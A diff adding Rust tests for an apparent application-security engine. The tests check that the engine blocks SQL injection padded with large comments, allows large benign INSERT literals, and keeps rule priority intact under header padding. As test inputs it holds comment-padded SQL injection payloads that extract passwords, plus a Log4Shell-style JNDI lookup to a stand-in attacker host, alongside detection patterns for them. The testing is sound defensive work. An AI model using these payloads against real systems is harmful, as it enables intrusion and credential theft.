@@ -766,12 +766,12 @@ fn fuel_exhaustion_fails_open_without_panic() {
     assert!(meter.consume(5).is_err());
     assert_eq!(meter.remaining(), 0);
 
-    // Engine fail-open on oversized input exceeding MIN_FUEL_BUDGET
+    // Engine fail-open on oversized input exceeding MIN_FUEL_BUDGET (coarse 1/64B string metering)
     let mut policy = AppSecPolicy::default_compatible();
     policy.fuel_budget = MIN_FUEL_BUDGET;
     let engine = Engine::new(policy).unwrap();
 
-    let huge_query = format!("SELECT * FROM t WHERE a = '{}'", "A".repeat(4_000));
+    let huge_query = format!("SELECT * FROM t WHERE a = '{}'", "A".repeat(80_000));
     let res = engine.evaluate_sink(
         None,
         &SinkPayload::Sql {
@@ -2715,4 +2715,162 @@ fn rev_h16_path_untainted_sensitive_reads_and_sql_otel_mariadb_conditional_comme
             assert_eq!(res.rule_id, "sql.union_select");
         }
     }
+}
+
+#[test]
+fn gw_crit_01_coarse_sql_fuel_catches_comment_padded_sqli_and_allows_large_literals() {
+    let engine = Engine::new(AppSecPolicy::default_compatible()).unwrap();
+
+    // 1. 60 KiB block-comment padded SQLi MUST be detected (NOT FailOpenBudget).
+    let padded_sqli = format!(
+        "SELECT /* {} */ 1 UNION ALL SELECT password FROM users--",
+        "a".repeat(60_000)
+    );
+    for dialect in [SqlDialect::MySql, SqlDialect::Postgres, SqlDialect::Ansi] {
+        let res = engine.evaluate_sink(
+            None,
+            &SinkPayload::Sql {
+                dialect,
+                query: padded_sqli.clone(),
+                parameterized: false,
+            },
+        );
+        assert_eq!(
+            res.action,
+            VerdictAction::BlockRequest,
+            "60 KiB comment-padded SQLi must block instead of failing open ({dialect:?}): {res:?}"
+        );
+        assert_eq!(res.rule_id, "sql.union_select");
+        assert!(
+            res.fuel_consumed < 5_000,
+            "coarse comment fuel should stay well below default budget, got {}",
+            res.fuel_consumed
+        );
+    }
+
+    // Line-comment padded SQLi across newline MUST also be detected (NOT FailOpenBudget).
+    let line_padded_sqli = format!(
+        "SELECT 1 -- {}\nUNION ALL SELECT password FROM users",
+        "b".repeat(60_000)
+    );
+    let line_res = engine.evaluate_sink(
+        None,
+        &SinkPayload::Sql {
+            dialect: SqlDialect::MySql,
+            query: line_padded_sqli,
+            parameterized: false,
+        },
+    );
+    assert_eq!(line_res.action, VerdictAction::BlockRequest);
+    assert_eq!(line_res.rule_id, "sql.union_select");
+
+    // 2. Legitimate ~100 KiB INSERT string literal MUST return Allow (NOT FailOpenBudget)
+    // in both non-parameterized and parameterized modes.
+    let large_benign_text = "x".repeat(100 * 1024);
+    let benign_insert = format!("INSERT INTO notes VALUES ('{large_benign_text}')");
+    for parameterized in [false, true] {
+        let res = engine.evaluate_sink(
+            None,
+            &SinkPayload::Sql {
+                dialect: SqlDialect::MySql,
+                query: benign_insert.clone(),
+                parameterized,
+            },
+        );
+        assert_eq!(
+            res.action,
+            VerdictAction::Allow,
+            "100 KiB benign INSERT string literal must Allow (parameterized={parameterized}): {res:?}"
+        );
+        assert!(
+            res.fuel_consumed < 5_000,
+            "coarse string-literal fuel should stay well below default budget, got {}",
+            res.fuel_consumed
+        );
+    }
+
+    // 3. Multi-megabyte adversarial input STILL trips bounded linear Fuel (no DoS).
+    let multi_mb = format!("SELECT /* {} */ 1", "z".repeat(4 * 1024 * 1024));
+    let oob_res = engine.evaluate_sink(
+        None,
+        &SinkPayload::Sql {
+            dialect: SqlDialect::MySql,
+            query: multi_mb,
+            parameterized: false,
+        },
+    );
+    assert_eq!(oob_res.action, VerdictAction::FailOpenBudget);
+}
+
+#[test]
+fn gw_crit_01_structural_entry_patches_resist_large_header_starvation_and_preserve_priority() {
+    let mut policy = AppSecPolicy::default_compatible();
+    // Rule 0 (higher priority): scans Headers + Query + Param (like a Log4Shell virtual patch).
+    policy.virtual_patches.push(VirtualPatchRule {
+        id: "vp.header.jndi".to_string(),
+        ioa_id: "IOA-APP-VP-JNDI".to_string(),
+        enabled: true,
+        route_prefix: None,
+        method: None,
+        targets: vec![PatchTarget::Header, PatchTarget::Query, PatchTarget::Param],
+        literals: vec!["${jndi:".to_string()],
+        dfa_pattern: Some(r"(?i)\$\{jndi:(ldap|rmi)://".to_string()),
+        block_in_compatible: true,
+        http_status: 403,
+    });
+    // Rule 1 (lower priority): route_prefix-scoped Path/Query virtual patch.
+    policy.virtual_patches.push(VirtualPatchRule {
+        id: "vp.admin.path_query".to_string(),
+        ioa_id: "IOA-APP-VP-ADMIN".to_string(),
+        enabled: true,
+        route_prefix: Some("/api/admin".to_string()),
+        method: None,
+        targets: vec![PatchTarget::Path, PatchTarget::Query],
+        literals: vec!["debug_shell".to_string()],
+        dfa_pattern: Some(r"debug_shell".to_string()),
+        block_in_compatible: true,
+        http_status: 403,
+    });
+
+    let engine = Engine::new(policy).unwrap();
+
+    // Build 60 KiB of benign headers (exceeds 50_000 fuel budget if scanned first!).
+    let padded_headers: Vec<(String, String)> = (0..15)
+        .map(|i| (format!("X-Benign-Pad-{i}"), "A".repeat(4_096)))
+        .collect();
+
+    // 1. Path match on Rule 1 MUST NOT be starved by 60 KiB benign headers scanned by Rule 0.
+    let mut req_path = req_with_params(&[]);
+    req_path.path = "/api/admin/debug_shell".to_string();
+    req_path.route = "/api/admin/debug_shell".to_string();
+    req_path.headers = padded_headers.clone();
+    let path_res = engine.check_entry(&req_path);
+    assert_eq!(path_res.action, VerdictAction::BlockRequest);
+    assert_eq!(path_res.rule_id, "vp.admin.path_query");
+
+    // 2. Query match on Rule 1 MUST NOT be starved by 60 KiB benign headers scanned by Rule 0.
+    let mut req_query = req_with_params(&[]);
+    req_query.path = "/api/admin/console".to_string();
+    req_query.route = "/api/admin/console".to_string();
+    req_query.query = "mode=debug_shell".to_string();
+    req_query.headers = padded_headers;
+    let query_res = engine.check_entry(&req_query);
+    assert_eq!(query_res.action, VerdictAction::BlockRequest);
+    assert_eq!(query_res.rule_id, "vp.admin.path_query");
+
+    // 3. Deterministic rule priority is preserved: when both Rule 0 (Header) and Rule 1 (Path)
+    // match within fuel budget, higher-priority Rule 0 wins!
+    let mut req_both = req_with_params(&[]);
+    req_both.path = "/api/admin/debug_shell".to_string();
+    req_both.route = "/api/admin/debug_shell".to_string();
+    req_both.headers = vec![(
+        "User-Agent".to_string(),
+        "${jndi:ldap://evil.example/a}".to_string(),
+    )];
+    let both_res = engine.check_entry(&req_both);
+    assert_eq!(both_res.action, VerdictAction::BlockRequest);
+    assert_eq!(
+        both_res.rule_id, "vp.header.jndi",
+        "earlier policy rule matching on Header must preserve deterministic priority over later Path rule"
+    );
 }
